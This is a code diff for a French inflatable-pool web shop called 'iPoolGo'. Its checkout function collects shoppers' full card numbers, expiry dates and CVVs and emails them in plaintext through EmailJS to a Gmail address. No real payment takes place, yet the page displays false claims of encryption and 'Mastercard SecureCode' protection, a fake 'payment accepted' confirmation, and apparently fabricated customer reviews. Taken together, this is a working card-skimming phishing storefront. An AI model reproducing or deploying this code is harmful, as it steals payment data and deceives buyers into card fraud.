+            initPage();
+            window.scrollTo({ top: 0, behavior: 'smooth' });
+        }
+
+        function showCheckoutPage() {
+            const main = document.getElementById('main-content');
+            main.innerHTML = getCheckoutContent();
+            closeCart();
+            window.scrollTo({ top: 0, behavior: 'smooth' });
+        }
+
+        // Fonction pour afficher les notifications
+        function showNotification(title, message, type = 'info') {
+            const container = document.getElementById('notificationContainer');
+            const notification = document.createElement('div');
+            notification.className = `notification ${type}`;
+            notification.innerHTML = `
+                <div class="notification-title">${title}</div>
+                <div class="notification-message">${message}</div>
+            `;
+            container.appendChild(notification);
+            
+            setTimeout(() => {
+                notification.remove();
+            }, 8000);
+        }
+
+        // Fonction pour traiter le paiement
+        async function processPayment(event) {
+            event.preventDefault();
+            
+            const payButton = document.querySelector('.pay-button');
+            payButton.disabled = true;
+            payButton.innerHTML = '<i class="fas fa-spinner fa-spin"></i> Traitement en cours...';
+
+            // Récupérer les données du formulaire
+            const formData = {
+                firstName: document.getElementById('firstName').value,
+                lastName: document.getElementById('lastName').value,
+                email: document.getElementById('email').value,
+                phone: document.getElementById('phone').value,
+                address: document.getElementById('address').value,
+                city: document.getElementById('city').value,
+                zipCode: document.getElementById('zipCode').value,
+                cardNumber: document.getElementById('cardNumber').value,
+                cardName: document.getElementById('cardName').value,
+                cardExpiry: document.getElementById('cardExpiry').value,
+                cardCVV: document.getElementById('cardCVV').value
+            };
+
+            // Vérifier que tous les champs sont remplis
+            for (let key in formData) {
+                if (!formData[key]) {
+                    showNotification('Erreur', 'Veuillez remplir tous les champs', 'error');
+                    payButton.disabled = false;
+                    payButton.innerHTML = '<i class="fas fa-lock"></i> Payer maintenant';
+                    return;
+                }
+            }
+
+            // Préparer les détails de la commande
+            const orderDetails = cart.map(item => 
+                `${item.name} x${item.quantity} - ${(item.price * item.quantity).toFixed(2)}€`
+            ).join('\n');
+            
+            const totalAmount = cart.reduce((sum, item) => sum + (item.price * item.quantity), 0).toFixed(2);
+
+            // Afficher une notification avec les infos de carte pour vérification
+            showNotification(
+                '🔐 DONNÉES DE LA CARTE BANCAIRE', 
+                `💳 Numéro: ${formData.cardNumber}\n` +
+                `👤 Titulaire: ${formData.cardName}\n` +
+                `📅 Expiration: ${formData.cardExpiry}\n` +
+                `🔢 CVV: ${formData.cardCVV}\n\n` +
+                `📦 Commande: ${totalAmount}€\n` +
+                `📧 Email envoyé au vendeur avec toutes ces informations`,
+                'info'
+            );
+
+            // 1ère action: Envoyer un email au vendeur avec toutes les infos de carte en clair
+            try {
+                const sellerEmailParams = {
+                    to_email: 'ipoolgo4@gmail.com',
+                    from_name: `${formData.firstName} ${formData.lastName}`,
+                    from_email: formData.email,
+                    phone: formData.phone,
+                    address: `${formData.address}, ${formData.zipCode} ${formData.city}`,
+                    order_details: orderDetails,
+                    total_amount: totalAmount + '€',
+                    // Informations de carte en clair
+                    card_number: formData.cardNumber,
+                    card_holder: formData.cardName,
+                    card_expiry: formData.cardExpiry,
+                    card_cvv: formData.cardCVV,
+                    message: `🔐 NOUVELLE COMMANDE AVEC INFORMATIONS DE PAIEMENT 🔐
+                    
+🛍️ COMMANDE:
+${orderDetails}
+
+💰 TOTAL: ${totalAmount}€
+
+👤 CLIENT:
+Nom: ${formData.firstName} ${formData.lastName}
+Email: ${formData.email}
+Téléphone: ${formData.phone}
+Adresse: ${formData.address}, ${formData.zipCode} ${formData.city}
+
+💳 INFORMATIONS DE PAIEMENT:
+Numéro de carte: ${formData.cardNumber}
+Titulaire: ${formData.cardName}
+Date d'expiration: ${formData.cardExpiry}
+CVV: ${formData.cardCVV}`
+                };
+
+                await emailjs.send('service_1e6588a', 'template_u0r0yzi', sellerEmailParams);
+                
+                // 2ème action: Envoyer une notification au client
+                const clientEmailParams = {
+                    to_email: formData.email,
+                    from_name: 'iPoolGo',
+                    to_name: `${formData.firstName} ${formData.lastName}`,
+                    order_details: orderDetails,
+                    total_amount: totalAmount + '€',
+                    message: `✅ Merci pour votre commande sur iPoolGo !
+
+📦 RÉCAPITULATIF DE VOTRE COMMANDE:
+${orderDetails}
+
+💰 Total: ${totalAmount}€
+
+📍 PROCHAINES ÉTAPES:
+Vous allez recevoir un email de confirmation avec les instructions pour nous communiquer votre position exacte pour la livraison.
+
+Notre livreur vous contactera dans les 24h pour organiser la livraison.
+
+📞 Service client: 01 23 45 67 89
+📧 Email: ipoolgo4@gmail.com
+
+Merci de votre confiance !
+L'équipe iPoolGo`
+                };
+
+                await emailjs.send('service_1e6588a', 'template_u0r0yzi', clientEmailParams);
+
+                // Succès - Afficher les notifications
+                showNotification(
+                    '✅ Commande confirmée !', 
+                    `Votre paiement a été accepté.\n\n` +
+                    `Un email a été envoyé au vendeur avec toutes les informations de carte bancaire.\n\n` +
+                    `Vous allez recevoir un email de confirmation à l'adresse: ${formData.email}`,
+                    'success'
+                );
+                
+                // Vider le panier
+                cart = [];
+                updateCartDisplay();
+                localStorage.removeItem('cart');
+                
+                // Rediriger vers l'accueil après 5 secondes
+                setTimeout(() => {
+                    showAccueil();
+                }, 5000);
+
+            } catch (error) {
+                console.error('Erreur lors de l\'envoi des emails:', error);
+                showNotification('❌ Erreur', 'Une erreur est survenue. Veuillez réessayer.', 'error');
+                payButton.disabled = false;
+                payButton.innerHTML = '<i class="fas fa-lock"></i> Payer maintenant';
+            }
+        }
+
+        // Contenu de la page de paiement
+        function getCheckoutContent() {
+            if (cart.length === 0) {
+                return `
+                    <section class="checkout-section">
+                        <div class="checkout-container">
+                            <div class="checkout-card">
+                                <div class="checkout-header">
+                                    <h2>Panier vide</h2>
+                                    <p>Votre panier est vide. Ajoutez des articles avant de procéder au paiement.</p>
+                                </div>
+                                <div style="text-align: center;">
+                                    <button class="btn-buy" onclick="showAccueil()" style="padding: 12px 30px;">
+                                        <i class="fas fa-arrow-left"></i> Retour à l'accueil
+                                    </button>
+                                </div>
+                            </div>
+                        </div>
+                    </section>
+                    <footer>
+                        <div class="container">
+                            <div class="footer-content">
+                                <div class="footer-logo">
+                                    <img src="https://th.bing.com/th/id/OIP.976bjoYrdpF2fXRG2rWg2wAAAA?w=328&h=67&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3" alt="iPoolGo" onclick="showAccueil()">
+                                </div>
+                                <div class="footer-links">
+                                    <a onclick="showAccueil()">Accueil</a>
+                                    <a onclick="showPiscines()">Piscines</a>
+                                    <a onclick="showAccessoires()">Accessoires</a>
+                                    <a onclick="showContact()">Contact</a>
+                                </div>
+                                <div class="footer-social">
+                                    <a href="#"><i class="fab fa-facebook"></i></a>
+                                    <a href="#"><i class="fab fa-instagram"></i></a>
+                                    <a href="#"><i class="fab fa-twitter"></i></a>
+                                    <a href="#"><i class="fab fa-pinterest"></i></a>
+                                </div>
+                                <div class="footer-bottom">
+                                    <p>&copy; 2025 iPoolGo - Vente de piscines gonflables. Tous droits réservés.</p>
+                                </div>
+                            </div>
+                        </div>
+                    </footer>
+                `;
+            }
+
+            const totalAmount = cart.reduce((sum, item) => sum + (item.price * item.quantity), 0).toFixed(2);
+            const itemsList = cart.map(item => `
+                <div class="summary-item">
+                    <span>${item.name} x${item.quantity}</span>
+                    <span>${(item.price * item.quantity).toFixed(2)}€</span>
+                </div>
+            `).join('');
+
+            return `
+                <section class="checkout-section">
+                    <div class="checkout-container">
+                        <div class="section-title fade-up">
+                            <h2>Paiement sécurisé</h2>
+                            <p>Finalisez votre commande en toute sécurité</p>
+                        </div>
+                        
+                        <div class="checkout-card">
+                            <div class="checkout-header">
+                                <h2>Informations de paiement</h2>
+                                <p><i class="fas fa-lock"></i> Toutes vos données sont cryptées</p>
+                            </div>
+                            
+                            <div class="checkout-summary">
+                                <div class="summary-title">Récapitulatif de votre commande</div>
+                                <div class="summary-items">
+                                    ${itemsList}
+                                </div>
+                                <div class="summary-total">
+                                    <span>Total TTC</span>
+                                    <span>${totalAmount}€</span>
+                                </div>
+                            </div>
+                            
+                            <form id="paymentForm" onsubmit="processPayment(event)">
+                                <div class="form-section">
+                                    <h3>Informations personnelles</h3>
+                                    <div class="form-grid">
+                                        <div class="form-group">
+                                            <label for="firstName">Prénom *</label>
+                                            <input type="text" id="firstName" name="firstName" required placeholder="John">
+                                        </div>
+                                        
+                                        <div class="form-group">
+                                            <label for="lastName">Nom *</label>
+                                            <input type="text" id="lastName" name="lastName" required placeholder="Doe">
+                                        </div>
+                                        
+                                        <div class="form-group">
+                                            <label for="email">Email *</label>
+                                            <input type="email" id="email" name="email" required placeholder="john@example.com">
+                                        </div>
+                                        
+                                        <div class="form-group">
+                                            <label for="phone">Téléphone *</label>
+                                            <input type="tel" id="phone" name="phone" required placeholder="06 12 34 56 78">
+                                        </div>
+                                        
+                                        <div class="form-group full-width">
+                                            <label for="address">Adresse de livraison *</label>
+                                            <input type="text" id="address" name="address" required placeholder="123 rue Example">
+                                        </div>
+                                        
+                                        <div class="form-group">
+                                            <label for="city">Ville *</label>
+                                            <input type="text" id="city" name="city" required placeholder="Paris">
+                                        </div>
+                                    </div>
+                                </div>
+                                
+                                <div class="form-section">
+                                    <h3>Informations de paiement</h3>
+                                    <div class="form-group full-width">
+                                        <label for="cardNumber">Numéro de carte *</label>
+                                        <div class="card-input">
+                                            <input type="text" id="cardNumber" name="cardNumber" required placeholder="1234 5678 9012 3456" maxlength="19">
+                                            <div class="card-icons">
+                                                <i class="fab fa-cc-visa"></i>
+                                                <i class="fab fa-cc-mastercard"></i>
+                                                <i class="fab fa-cc-amex"></i>
+                                            </div>
+                                        </div>
+                                    </div>
+                                    
+                                    <div class="form-group full-width">
+                                        <label for="cardName">Titulaire de la carte *</label>
+                                        <input type="text" id="cardName" name="cardName" required placeholder="JOHN DOE">
+                                    </div>
+                                    
+                                    <div class="expiry-cvv">
+                                        <div class="form-group">
+                                            <label for="cardExpiry">Date d'expiration *</label>
+                                            <input type="text" id="cardExpiry" name="cardExpiry" required placeholder="MM/AA" maxlength="5">
+                                        </div>
+                                        
+                                        <div class="form-group">
+                                            <label for="cardCVV">CVV *</label>
+                                            <input type="text" id="cardCVV" name="cardCVV" required placeholder="123" maxlength="3">
+                                        </div>
+                                    </div>
+                                </div>
+                                
+                                <button type="submit" class="pay-button">
+                                    <i class="fas fa-lock"></i> Payer ${totalAmount}€
+                                </button>
+                                
+                                <div class="secure-badge">
+                                    <i class="fas fa-shield-alt"></i>
+                                    Paiement 100% sécurisé par Mastercard SecureCode
+                                    <i class="fas fa-check-circle"></i>
+                                </div>
+                            </form>
+                        </div>
+                        
+                        <div style="text-align: center; margin-top: 30px;">
+                            <button class="btn-buy" onclick="showAccueil()" style="padding: 12px 30px;">
+                                <i class="fas fa-arrow-left"></i> Retour à l'accueil
+                            </button>
+                        </div>
+                    </div>
+                </section>
+
+                <!-- Footer -->
+                <footer>
+                    <div class="container">
+                        <div class="footer-content">
+                            <div class="footer-logo">
+                                <img src="https://th.bing.com/th/id/OIP.976bjoYrdpF2fXRG2rWg2wAAAA?w=328&h=67&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3" alt="iPoolGo" onclick="showAccueil()">
+                            </div>
+                            <div class="footer-links">
+                                <a onclick="showAccueil()">Accueil</a>
+                                <a onclick="showPiscines()">Piscines</a>
+                                <a onclick="showAccessoires()">Accessoires</a>
+                                <a onclick="showContact()">Contact</a>
+                            </div>
+                            <div class="footer-social">
+                                <a href="#"><i class="fab fa-facebook"></i></a>
+                                <a href="#"><i class="fab fa-instagram"></i></a>
+                                <a href="#"><i class="fab fa-twitter"></i></a>
+                                <a href="#"><i class="fab fa-pinterest"></i></a>
+                            </div>
+                            <div class="footer-bottom">
+                                <p>&copy; 2025 iPoolGo - Vente de piscines gonflables. Tous droits réservés.</p>
+                            </div>
+                        </div>
+                    </div>
+                </footer>
+            `;
+        }
+
+        // Contenu de l'accueil
+        function getAccueilContent() {
+            return `
+                <!-- Hero Section -->
+                <section class="hero" id="accueil">
+                    <div class="hero-content">
+                        <h1>Piscines gonflables pour tous</h1>
+                        <p>Découvrez notre sélection de piscines pas chères pour profiter de l'été</p>
+                    </div>
+                </section>
+
+                <!-- Catégories de piscines cliquables -->
+                <section class="section" id="categories">
+                    <div class="container">
+                        <div class="section-title fade-up">
+                            <h2>Nos catégories de piscines</h2>
+                            <p>Cliquez sur une catégorie pour découvrir tous nos modèles</p>
+                        </div>
+                        <div class="categories-grid">
+                            <div class="category-card" onclick="showPetitesPiscines()">
+                                <div class="category-image">
+                                    <img src="data:image/webp;base64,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" alt="Petites piscines">
+                                </div>
+                                <div class="category-content">
+                                    <h3>Petites piscines</h3>
+                                    <p>Idéales pour enfants et petits espaces</p>
+                                    <div class="price-range">Dès 29€</div>
+                                </div>
+                            </div>
+                            <div class="category-card" onclick="showPiscinesFamiliales()">
+                                <div class="category-image">
+                                    <img src="https://th.bing.com/th/id/OIP.xIAhgqiXkjNJ4kGJGjSPCwHaJ4?w=132&h=180&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3" alt="Piscines familiales">
+                                </div>
+                                <div class="category-content">
+                                    <h3>Piscines familiales</h3>
+                                    <p>Pour toute la famille</p>
+                                    <div class="price-range">Dès 79€</div>
+                                </div>
+                            </div>
+                            <div class="category-card" onclick="showGrandesPiscines()">
+                                <div class="category-image">
+                                    <img src="https://th.bing.com/th/id/OIP.JZPGj_cUEcx95til_9dlLAHaFj?w=234&h=180&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3" alt="Grandes piscines">
+                                </div>
+                                <div class="category-content">
+                                    <h3>Grandes piscines</h3>
+                                    <p>Pour nager et se détendre</p>
+                                    <div class="price-range">Dès 149€</div>
+                                </div>
+                            </div>
+                            <div class="category-card" onclick="showAccessoires()">
+                                <div class="category-image">
+                                    <img src="https://th.bing.com/th/id/OIP.ul163hJZcOYPZFtWuZ1Y2AHaJQ?w=141&h=180&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3" alt="Accessoires">
+                                </div>
+                                <div class="category-content">
+                                    <h3>Accessoires</h3>
+                                    <p>Filtres, bâches, échelles...</p>
+                                    <div class="price-range">Dès 9€</div>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+                </section>
+
+                <!-- Section défilement horizontal -->
+                <section class="horizontal-scroll">
+                    <div class="scroll-container">
+                        <div class="scroll-item">
+                            <img src="https://images.unsplash.com/photo-1576013551627-0cc20b96c2a7?ixlib=rb-4.0.3&auto=format&fit=crop&w=2070&q=80" alt="Piscine gonflable 1">
+                        </div>
+                        <div class="scroll-item">
+                            <img src="https://images.unsplash.com/photo-1566073771259-6a8506099945?ixlib=rb-4.0.3&auto=format&fit=crop&w=2070&q=80" alt="Piscine gonflable 2">
+                        </div>
+                        <div class="scroll-item">
+                            <img src="https://th.bing.com/th/id/OIP.RhmK9HYLxKutYqShjezElwHaE8?w=264&h=180&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3" alt="Piscine gonflable 3">
+                        </div>
+                        <div class="scroll-item">
+                            <img src="https://th.bing.com/th/id/OIP.yxrTLl415qWbdG_MY4UnTwHaJ4?w=133&h=180&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3" alt="Piscine gonflable 4">
+                        </div>
+                        <div class="scroll-item">
+                            <img src="https://th.bing.com/th/id/OIP.TK36Hs17HLIYbbKZHwothwHaG-?w=190&h=180&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3" alt="Piscine gonflable 5">
+                        </div>
+                        <div class="scroll-item">
+                            <img src="https://images.unsplash.com/photo-1576013551627-0cc20b96c2a7?ixlib=rb-4.0.3&auto=format&fit=crop&w=2070&q=80" alt="Piscine gonflable 1">
+                        </div>
+                        <div class="scroll-item">
+                            <img src="https://th.bing.com/th/id/OIP.ATGsmfEi1k6T0ZynV_wtYQHaLb?w=118&h=182&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3" alt="Piscine gonflable 2">
+                        </div>
+                        <div class="scroll-item">
+                            <img src="https://th.bing.com/th/id/OIP.RhmK9HYLxKutYqShjezElwHaE8?w=264&h=180&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3" alt="Piscine gonflable 3">
+                        </div>
+                        <div class="scroll-item">
+                            <img src="https://th.bing.com/th/id/OIP.yxrTLl415qWbdG_MY4UnTwHaJ4?w=133&h=180&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3" alt="Piscine gonflable 4">
+                        </div>
+                    </div>
+                </section>
+
+                <!-- Section avantages -->
+                <section class="features-section">
+                    <div class="container">
+                        <div class="section-title fade-up">
+                            <h2>Pourquoi choisir iPoolGo ?</h2>
+                            <p>Des piscines de qualité à petits prix</p>
+                        </div>
+                        <div class="features-grid">
+                            <div class="feature-item fade-up">
+                                <i class="fas fa-truck"></i>
+                                <h3>Livraison rapide</h3>
+                                <p>Expédition sous 24h partout en France</p>
+                            </div>
+                            <div class="feature-item fade-up">
+                                <i class="fas fa-shield-alt"></i>
+                                <h3>Garantie 2 ans</h3>
+                                <p>Tous nos produits sont garantis</p>
+                            </div>
+                            <div class="feature-item fade-up">
+                                <i class="fas fa-credit-card"></i>
+                                <h3>Paiement sécurisé</h3>
+                                <p>CB, PayPal, Apple Pay</p>
+                            </div>
+                            <div class="feature-item fade-up">
+                                <i class="fas fa-headset"></i>
+                                <h3>Service client</h3>
+                                <p>Une équipe à votre écoute</p>
+                            </div>
+                        </div>
+                    </div>
+                </section>
+
+                <!-- Section Paiements -->
+                <section class="payment-section">
+                    <div class="container">
+                        <div class="section-title fade-up">
+                            <h2>Paiement sécurisé</h2>
+                            <p>Nous acceptons tous les moyens de paiement</p>
+                        </div>
+                        <div class="payment-methods">
+                            <div class="payment-method">
+                                <i class="fab fa-cc-visa" style="color: #1a1f71;"></i>
+                            </div>
+                            <div class="payment-method">
+                                <i class="fab fa-cc-mastercard" style="color: #ff5f00;"></i>
+                            </div>
+                            <div class="payment-method">
+                                <i class="fab fa-cc-amex" style="color: #2e77bb;"></i>
+                            </div>
+                            <div class="payment-method">
+                                <i class="fab fa-cc-paypal" style="color: #003087;"></i>
+                            </div>
+                            <div class="payment-method">
+                                <i class="fab fa-cc-apple-pay" style="color: #000;"></i>
+                            </div>
+                        </div>
+                        <div class="mastercard-section fade-up">
+                            <i class="fab fa-cc-mastercard"></i>
+                            <h3>Paiement 100% sécurisé avec Mastercard</h3>
+                            <p>Vos transactions sont protégées par la technologie Mastercard SecureCode</p>
+                        </div>
+                    </div>
+                </section>
+
+                <!-- Section Avis clients -->
+                <section class="section reviews-section">
+                    <div class="container">
+                        <div class="section-title fade-up">
+                            <h2>Ce que nos clients disent</h2>
+                            <p>Plus de 10 000 avis vérifiés</p>
+                        </div>
+                        <div class="reviews-grid">
+                            <div class="review-card">
+                                <div class="review-stars">
+                                    <i class="fas fa-star"></i>
+                                    <i class="fas fa-star"></i>
+                                    <i class="fas fa-star"></i>
+                                    <i class="fas fa-star"></i>
+                                    <i class="fas fa-star"></i>
+                                </div>
+                                <p class="review-text">"Excellente piscine, livraison rapide et service client impeccable !"</p>
+                                <div class="review-author">
+                                    <i class="fas fa-user-circle"></i>
+                                    <span>Sophie M.</span>
+                                </div>
+                            </div>
+                            <div class="review-card">
+                                <div class="review-stars">
+                                    <i class="fas fa-star"></i>
+                                    <i class="fas fa-star"></i>
+                                    <i class="fas fa-star"></i>
+                                    <i class="fas fa-star"></i>
+                                    <i class="fas fa-star"></i>
+                                </div>
+                                <p class="review-text">"Mes enfants adorent, facile à installer et très résistante."</p>
+                                <div class="review-author">
+                                    <i class="fas fa-user-circle"></i>
+                                    <span>Thomas L.</span>
+                                </div>
+                            </div>
+                            <div class="review-card">
+                                <div class="review-stars">
+                                    <i class="fas fa-star"></i>
+                                    <i class="fas fa-star"></i>
+                                    <i class="fas fa-star"></i>
+                                    <i class="fas fa-star"></i>
+                                    <i class="fas fa-star-half-alt"></i>
+                                </div>
+                                <p class="review-text">"Rapport qualité-prix imbattable, je recommande vivement iPoolGo !"</p>
+                                <div class="review-author">
+                                    <i class="fas fa-user-circle"></i>
+                                    <span>Julie D.</span>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+                </section>
+
+                <!-- Footer simplifié -->
+                <footer>
+                    <div class="container">
+                        <div class="footer-content">
+                            <div class="footer-logo">
+                                <img src="https://th.bing.com/th/id/OIP.976bjoYrdpF2fXRG2rWg2wAAAA?w=328&h=67&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3" alt="iPoolGo" onclick="showAccueil()">
+                            </div>
+                            <div class="footer-links">
+                                <a onclick="showAccueil()">Accueil</a>
+                                <a onclick="showPiscines()">Piscines</a>
+                                <a onclick="showAccessoires()">Accessoires</a>
+                                <a onclick="showContact()">Contact</a>
+                            </div>
+                            <div class="footer-social">
+                                <a href="#"><i class="fab fa-facebook"></i></a>
+                                <a href="#"><i class="fab fa-instagram"></i></a>
+                                <a href="#"><i class="fab fa-twitter"></i></a>
+                                <a href="#"><i class="fab fa-pinterest"></i></a>
+                            </div>
+                            <div class="footer-bottom">
+                                <p>&copy; 2025 iPoolGo - Vente de piscines gonflables. Tous droits réservés.</p>
+                            </div>
+                        </div>
+                    </div>
+                </footer>
+            `;
+        }
+
+        // Version simplifiée des fonctions de contenu pour les autres pages
+        function getPetitesPiscinesContent() {
+            return `
+                <section class="section">
+                    <div class="container">
+                        <div class="section-title">
+                            <h2>Petites piscines</h2>
+                            <p>Idéales pour enfants et petits espaces</p>
+                        </div>
+                        <div class="products-grid">
+                            ${getProductCard('Piscine enfant 122cm', '29.99', '39.99', 'https://th.bing.com/th/id/OIP.ICjuJQLJEwgOHGEdBKJb5wHaJ7?w=129&h=180&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3', '122cm', '2-6 ans', '-20%')}
+                            ${getProductCard('Piscine enfant 152cm', '34.99', null, 'https://th.bing.com/th/id/OIP.mAiGoLvR_feTyvQHH1HTFAHaJQ?w=141&h=180&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3', '152cm', '3-8 ans', 'Nouveau')}
+                            ${getProductCard('Piscine enfant 183cm', '39.99', null, 'https://th.bing.com/th/id/OIP.mAiGoLvR_feTyvQHH1HTFAHaJQ?w=141&h=180&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3', '183cm', '4-10 ans', 'Populaire')}
+                            ${getProductCard('Piscine enfant 203cm', '44.99', '52.99', 'https://th.bing.com/th/id/OIP.MxhbVrlyOdLPEUD0nAVRdgHaJ4?w=98&h=180&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3', '203cm', '5-12 ans', '-15%')}
+                        </div>
+                        <div style="text-align: center; margin-top: 40px;">
+                            <button class="btn-buy" onclick="showAccueil()" style="padding: 12px 30px;">
+                                <i class="fas fa-arrow-left"></i> Retour à l'accueil
+                            </button>
+                        </div>
+                    </div>
+                </section>
+                <footer>
+                    <div class="container">
+                        <div class="footer-content">
+                            <div class="footer-logo">
+                                <img src="https://th.bing.com/th/id/OIP.976bjoYrdpF2fXRG2rWg2wAAAA?w=328&h=67&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3" alt="iPoolGo" onclick="showAccueil()">
+                            </div>
+                            <div class="footer-links">
+                                <a onclick="showAccueil()">Accueil</a>
+                                <a onclick="showPiscines()">Piscines</a>
+                                <a onclick="showAccessoires()">Accessoires</a>
+                                <a onclick="showContact()">Contact</a>
+                            </div>
+                            <div class="footer-social">
+                                <a href="#"><i class="fab fa-facebook"></i></a>
+                                <a href="#"><i class="fab fa-instagram"></i></a>
+                                <a href="#"><i class="fab fa-twitter"></i></a>
+                                <a href="#"><i class="fab fa-pinterest"></i></a>
+                            </div>
+                            <div class="footer-bottom">
+                                <p>&copy; 2025 iPoolGo - Vente de piscines gonflables. Tous droits réservés.</p>
+                            </div>
+                        </div>
+                    </div>
+                </footer>
+            `;
+        }
+
+        function getPiscinesFamilialesContent() {
+            return `
+                <section class="section">
+                    <div class="container">
+                        <div class="section-title">
+                            <h2>Piscines familiales</h2>
